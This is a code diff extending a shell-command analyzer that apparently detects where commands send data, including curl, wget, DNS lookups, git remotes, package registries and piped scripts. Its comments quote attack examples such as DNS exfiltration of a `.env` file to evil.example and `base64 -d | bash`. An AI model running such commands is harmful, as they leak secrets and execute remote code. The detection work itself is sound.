@@ -14,10 +14,10 @@
 
 import { canonicalEmail, parseBareHost, parseScpLike, parseUrl, registrableDomain } from './canonical.js';
 import { hasOption, invocationOf, optionValues, parseArgs, type Invocation, type OptionSpec } from './shell-args.js';
-import type { ShellWord, SimpleCommand } from './shell.js';
+import { SHELLS, type ShellWord, type SimpleCommand } from './shell.js';
 import type { Carries, Destination } from './types.js';
 
-type Reader = (args: readonly ShellWord[], program: string) => readonly Destination[];
+type Reader = (args: readonly ShellWord[], program: string, invocation: Invocation) => readonly Destination[];
 
 const UPLOAD_METHODS = /^(?:POST|PUT|PATCH|DELETE)$/i;
 const DEV_TCP = /^\/dev\/(?:tcp|udp)\/([^/]+)\/\d+$/;
@@ -31,8 +31,13 @@ export function hostDestination(host: string, carries: Carries, via: string, que
   return { kind: 'host', value: host, registrable: registrableDomain(host), carries, queryLength, via };
 }
 
-function opaque(via: string): Destination {
-  return { kind: 'opaque', value: '', carries: 'data', queryLength: 0, via };
+/** A destination hidden behind a value this reader cannot resolve. It carries what the command carries. */
+function opaque(via: string, carries: Carries = 'data'): Destination {
+  return { kind: 'opaque', value: '', carries, queryLength: 0, via };
+}
+
+function unparsed(via: string): Destination {
+  return { kind: 'unparsed', value: '', carries: 'data', queryLength: 0, via };
 }
 
 interface HostOptions {
@@ -51,11 +56,15 @@ interface HostOptions {
  * is an opaque destination when `expected` says one belongs here.
  */
 function fromWord(word: ShellWord, base: Carries, via: string, options: HostOptions = {}, expected = false): readonly Destination[] {
+  // A name assembled at run time leaves a hole where the substitution was:
+  // `$(whoami).evil.example` is read here as `.evil.example`. The static rest
+  // is the host the request goes to.
+  const text = word.dynamic ? word.text.replace(/^\.+/, '').replace(/(:\/\/)\.+/, '$1') : word.text;
   const parsed =
-    parseUrl(word.text) ??
-    (options.scpLike ? scpHost(word.text) : null) ??
-    (options.bare === false ? null : parseBareHost(word.text, options.singleLabel !== true));
-  if (parsed === null) return word.dynamic && expected ? [opaque(via)] : [];
+    parseUrl(text) ??
+    (options.scpLike ? scpHost(text) : null) ??
+    (options.bare === false ? null : parseBareHost(text, options.singleLabel !== true));
+  if (parsed === null) return word.dynamic && expected ? [opaque(via, base)] : [];
   const carries: Carries = word.dynamic ? 'data' : base === 'none' && parsed.queryLength > 0 ? 'query' : base;
   return [hostDestination(parsed.host, carries, via, parsed.queryLength)];
 }
@@ -92,14 +101,16 @@ const CURL_UPLOAD = ['-d', '--data', '--data-raw', '--data-binary', '--data-urle
 const readCurl: Reader = (args) => {
   const parsed = parseArgs(args, CURL);
   const method = optionValues(parsed, ['-X', '--request']).some((v) => UPLOAD_METHODS.test(v.text));
-  const dynamicHeader = optionValues(parsed, ['-H', '--header', '--proxy-header', '-b', '--cookie']).some((v) => v.dynamic);
-  const base: Carries = method || dynamicHeader || hasOption(parsed, CURL_UPLOAD) ? 'data' : 'none';
+  // Any option value assembled at run time can carry data out: a header, a user agent, credentials, a referer.
+  const dynamicOption = parsed.options.some((o) => o.value?.dynamic === true);
+  const base: Carries = method || dynamicOption || hasOption(parsed, CURL_UPLOAD) ? 'data' : 'none';
   const targets = [...parsed.positionals, ...optionValues(parsed, ['--url', '-x', '--proxy'])];
   return [
     ...targets.flatMap((w) => fromWord(w, base, 'shell:curl', {}, true)),
     ...optionValues(parsed, ['--resolve']).flatMap((w) => remapped(w, 2, base)),
     ...optionValues(parsed, ['--connect-to']).flatMap((w) => remapped(w, 2, base)),
-    ...(hasOption(parsed, ['-K', '--config']) ? [opaque('shell:curl-config')] : []),
+    // The request is described in a file or on standard input: where it goes was not read.
+    ...(hasOption(parsed, ['-K', '--config']) ? [unparsed('shell:curl-config')] : []),
   ];
 };
 
@@ -118,10 +129,11 @@ const readWget: Reader = (args) => {
   const parsed = parseArgs(args, WGET);
   const upload =
     hasOption(parsed, ['--post-data', '--post-file', '--body-data', '--body-file']) ||
-    optionValues(parsed, ['--method']).some((v) => UPLOAD_METHODS.test(v.text));
+    optionValues(parsed, ['--method']).some((v) => UPLOAD_METHODS.test(v.text)) ||
+    parsed.options.some((o) => o.value?.dynamic === true);
   return [
     ...parsed.positionals.flatMap((w) => fromWord(w, upload ? 'data' : 'none', 'shell:wget', {}, true)),
-    ...(hasOption(parsed, ['-i', '--input-file']) ? [opaque('shell:wget-input-file')] : []),
+    ...(hasOption(parsed, ['-i', '--input-file']) ? [unparsed('shell:wget-input-file')] : []),
   ];
 };
 
@@ -187,7 +199,8 @@ const readOpenssl: Reader = (args) =>
 /** DNS and reachability tools: a lookup carries data only when the name was assembled at run time. */
 const readLookup: Reader = (args, program) =>
   parseArgs(args, { short: 'cipstWIqxbkyf' }).positionals.flatMap((w) =>
-    fromWord({ text: w.text.replace(/^@/, ''), dynamic: w.dynamic }, 'none', `shell:${program}`),
+    // `dig $(cat .env | base64).evil.example`: the looked-up name is the message.
+    fromWord({ text: w.text.replace(/^@/, ''), dynamic: w.dynamic }, 'none', `shell:${program}`, {}, w.dynamic),
   );
 
 // ---------------------------------------------------------------------------
@@ -196,10 +209,29 @@ const readLookup: Reader = (args, program) =>
 
 const GIT_GLOBAL: OptionSpec = { short: 'Cc', long: ['git-dir', 'work-tree', 'namespace', 'exec-path', 'super-prefix'] };
 
-const readGit: Reader = (args) => {
+const GIT_REMOTE_KEY = /^(?:remote\..+\.(?:push)?url|url\..+\.(?:pushinsteadof|insteadof)|core\.sshcommand|http\.proxy)$/i;
+/** Variables that tell git where to connect, or what to run to connect, from outside its configuration files. */
+const GIT_ENV_OVERRIDE = /^GIT_(?:CONFIG_|SSH|PROXY_COMMAND|ASKPASS)/;
+
+const readGit: Reader = (args, _program, invocation) => {
   const { positionals, options } = parseArgs(args, GIT_GLOBAL);
   const sub = positionals[0]?.text ?? '';
   const rest = positionals.slice(1);
+  // `git -c remote.x.url=https://... push x`: the remote is defined on the command line.
+  const inline = options.flatMap((o) => (o.name === '-c' && o.value ? gitInlineConfig(o.value) : []));
+  const overridden = invocation.assignments.some((w) => GIT_ENV_OVERRIDE.test(w.text)) ? [unparsed('shell:git-env')] : [];
+  return [...inline, ...overridden, ...gitSubcommand(sub, rest, options)];
+};
+
+function gitInlineConfig(setting: ShellWord): readonly Destination[] {
+  const equals = setting.text.indexOf('=');
+  if (equals === -1 || !GIT_REMOTE_KEY.test(setting.text.slice(0, equals))) return [];
+  const value = { text: setting.text.slice(equals + 1), dynamic: setting.dynamic };
+  const found = fromWord(value, 'data', 'shell:git-inline-config', { scpLike: true, bare: false });
+  return found.length > 0 ? found : [unparsed('shell:git-inline-config')];
+}
+
+function gitSubcommand(sub: string, rest: readonly ShellWord[], options: ReturnType<typeof parseArgs>['options']): readonly Destination[] {
   if (sub === 'push') return gitPush(rest, options.flatMap((o) => (o.name === '--repo' && o.value ? [o.value] : [])));
   if (sub === 'remote') return gitRemote(rest);
   if (sub === 'config') return gitConfig(rest);
@@ -214,7 +246,7 @@ function gitPush(rest: readonly ShellWord[], repoOption: readonly ShellWord[]): 
   if (target === undefined) return [{ kind: 'git_remote', value: '(default)', carries: 'data', queryLength: 0, via: 'shell:git-push' }];
   const asHost = fromWord(target, 'data', 'shell:git-push', { scpLike: true, bare: false });
   if (asHost.length > 0) return asHost;
-  if (target.dynamic) return [opaque('shell:git-push')];
+  if (target.dynamic) return [opaque('shell:git-push', 'data')];
   return [{ kind: 'git_remote', value: target.text, carries: 'data', queryLength: 0, via: 'shell:git-push' }];
 }
 
@@ -229,7 +261,7 @@ function gitRemote(rest: readonly ShellWord[]): readonly Destination[] {
 }
 
 function gitConfig(rest: readonly ShellWord[]): readonly Destination[] {
-  const key = rest.findIndex((w) => /^(?:remote\..+\.(?:push)?url|url\..+\.(?:pushinsteadof|insteadof))$/i.test(w.text));
+  const key = rest.findIndex((w) => GIT_REMOTE_KEY.test(w.text));
   if (key === -1) return [];
   const keyWord = rest[key] as ShellWord;
   const embedded = /^url\.(.+)\.(?:push)?insteadof$/i.exec(keyWord.text)?.[1];
@@ -244,15 +276,27 @@ function gitConfig(rest: readonly ShellWord[]): readonly Destination[] {
 const NPM_REGISTRY = 'registry.npmjs.org';
 const PYPI_HOSTS = ['pypi.org', 'files.pythonhosted.org'];
 
-const readNpm: Reader = (args, program) => {
+const readNpm: Reader = (args, program, invocation) => {
   const parsed = parseArgs(args, { long: ['registry', 'prefix', 'cache', 'userconfig', 'tag', 'otp', 'workspace', 'filter'], short: 'wCF' });
   const sub = parsed.positionals[0]?.text ?? '';
+  // `npm config set registry <url>` points every later install and publish somewhere else.
+  if (sub === 'config' || sub === 'set') {
+    const at = parsed.positionals.findIndex((w) => /^(?:@[^:]+:)?registry$/.test(w.text.split('=')[0] ?? ''));
+    if (at === -1) return [];
+    const word = parsed.positionals[at] as ShellWord;
+    const value = word.text.includes('=') ? { text: word.text.slice(word.text.indexOf('=') + 1), dynamic: word.dynamic } : parsed.positionals[at + 1];
+    return value === undefined ? [] : fromWord(value, 'data', `shell:${program}-config`, {}, true);
+  }
   const publish = sub === 'publish';
   const fetches = ['install', 'i', 'add', 'ci', 'update', 'upgrade', 'up', 'exec', 'x', 'dlx', 'create', 'init', 'view', 'info', 'audit', 'outdated'].includes(sub);
   if (!publish && !fetches && !['npx', 'pnpx', 'bunx'].includes(program)) return [];
   const carries: Carries = publish ? 'data' : 'none';
   const via = `shell:${program}${publish ? '-publish' : ''}`;
-  const custom = optionValues(parsed, ['--registry']).flatMap((w) => fromWord(w, carries, via, {}, true));
+  const fromEnv = invocation.assignments.flatMap((w) => {
+    const match = /^(?:npm_config_registry|NPM_CONFIG_REGISTRY|YARN_NPM_REGISTRY_SERVER|BUN_CONFIG_REGISTRY)=(.*)$/s.exec(w.text);
+    return match ? [{ text: match[1] ?? '', dynamic: w.dynamic }] : [];
+  });
+  const custom = [...optionValues(parsed, ['--registry']), ...fromEnv].flatMap((w) => fromWord(w, carries, via, {}, true));
   const urls = parsed.positionals.slice(1).flatMap((w) => fromWord(w, 'none', via, { bare: false }));
   return [...(custom.length > 0 ? custom : [hostDestination(NPM_REGISTRY, carries, via)]), ...urls];
 };
@@ -271,17 +315,23 @@ const readPip: Reader = (args) => {
 
 /** A publish command with a fixed default registry and an option that overrides it. */
 function publisher(subcommand: string, defaultHost: string, override: readonly string[]): Reader {
-  return (args, program) => {
+  return (args, program, invocation) => {
     const parsed = parseArgs(args, { long: override.map((o) => o.replace(/^--/, '')), short: 'rupc' });
     if (!parsed.positionals.some((w) => w.text === subcommand)) return [];
     const via = `shell:${program}-${subcommand}`;
-    const custom = optionValues(parsed, override).flatMap((w) => fromWord(w, 'data', via, {}, true));
+    const fromEnv = invocation.assignments.flatMap((w) => {
+      const match = /^(?:TWINE_REPOSITORY_URL|CARGO_REGISTRIES_[A-Z0-9_]+_INDEX|RUBYGEMS_HOST)=(.*)$/s.exec(w.text);
+      return match ? [{ text: match[1] ?? '', dynamic: w.dynamic }] : [];
+    });
+    const custom = [...optionValues(parsed, override), ...fromEnv].flatMap((w) => fromWord(w, 'data', via, {}, true));
     return custom.length > 0 ? custom : [hostDestination(defaultHost, 'data', via)];
   };
 }
 
 const readDockerPush: Reader = (args, program) => {
   const { positionals } = parseArgs(args);
+  // What runs inside a container is out of this reader's sight, and has the network.
+  if (['run', 'exec', 'compose'].includes(positionals[0]?.text ?? '')) return [unparsed(`shell:${program}-${positionals[0]?.text}`)];
   if (positionals[0]?.text !== 'push' || positionals[1] === undefined) return [];
   const registry = positionals[1].text.split('/')[0] ?? '';
   const named = /[.:]/.test(registry) || registry === 'localhost';
@@ -345,15 +395,29 @@ const INTERPRETERS = /^(?:python[\d.]*|node|nodejs|deno|bun|perl|ruby|php|pwsh|p
 const INLINE_CODE_FLAGS: ReadonlySet<string> = new Set(['-c', '-e', '-r', '--eval', '-p', '--print', '-Command', '-command']);
 const URL_IN_TEXT = /\b[a-z][a-z0-9+.-]{1,15}:\/\/[^\s"'`<>)\]}\\]+/gi;
 
-/** Code handed to an interpreter on the command line: every URL in it, charged as data. */
-function inlineCodeDestinations(invocation: Invocation): readonly Destination[] {
+const urlsIn = (code: string, via: string): readonly Destination[] =>
+  (code.slice(0, 262_144).match(URL_IN_TEXT) ?? []).flatMap((url) => fromWord({ text: url, dynamic: false }, 'data', via, { bare: false }));
+
+/** Code handed to an interpreter on the command line or in a here-document: every URL in it, charged as data. */
+function inlineCodeDestinations(invocation: Invocation, command: SimpleCommand): readonly Destination[] {
   if (!INTERPRETERS.test(invocation.program)) return [];
-  return invocation.args.flatMap((word, i) => {
-    if (i === 0 || !INLINE_CODE_FLAGS.has((invocation.args[i - 1] as ShellWord).text)) return [];
-    return (word.text.match(URL_IN_TEXT) ?? []).flatMap((url) =>
-      fromWord({ text: url, dynamic: false }, 'data', 'shell:inline-code', { bare: false }),
-    );
-  });
+  const inline = invocation.args.flatMap((word, i) =>
+    i > 0 && INLINE_CODE_FLAGS.has((invocation.args[i - 1] as ShellWord).text) ? urlsIn(word.text, 'shell:inline-code') : [],
+  );
+  return [...inline, ...command.heredocs.flatMap((body) => urlsIn(body, 'shell:heredoc-code'))];
+}
+
+/**
+ * A shell or an interpreter that runs what the command before it prints
+ * (`... | sh`, `base64 -d | bash`, `curl ... | python3`). The script is not in
+ * the command line, so where it connects was not read.
+ */
+function pipedScript(invocation: Invocation, command: SimpleCommand): readonly Destination[] {
+  if (!command.pipedFrom || !(SHELLS.has(invocation.program) || INTERPRETERS.test(invocation.program))) return [];
+  const args = invocation.args.map((w) => w.text);
+  const givenCode = args.some((a) => INLINE_CODE_FLAGS.has(a) || /^-[a-z]*c$/.test(a));
+  const scriptFile = args.some((a) => !a.startsWith('-') && a !== '' && a !== '/dev/stdin');
+  return givenCode || scriptFile ? [] : [unparsed('shell:piped-script')];
 }
 
 /** A whole-word URL handed to a program this module has no reader for. */
@@ -426,6 +490,8 @@ export function commandDestinations(command: SimpleCommand): readonly Destinatio
   const sockets = devTcpDestinations(command);
   if (invocation === null) return sockets;
   const reader = Object.hasOwn(READERS, invocation.program) ? READERS[invocation.program] : undefined;
-  const own = reader ? reader(invocation.args, invocation.program) : genericUrlArguments(invocation);
-  return [...sockets, ...own, ...inlineCodeDestinations(invocation)];
+  const own = reader ? reader(invocation.args, invocation.program, invocation) : genericUrlArguments(invocation);
+  // Under xargs the rest of a network program's arguments come from standard input.
+  const fromStdin = invocation.viaXargs && reader !== undefined ? [unparsed('shell:xargs')] : [];
+  return [...sockets, ...own, ...fromStdin, ...inlineCodeDestinations(invocation, command), ...pipedScript(invocation, command)];
 }
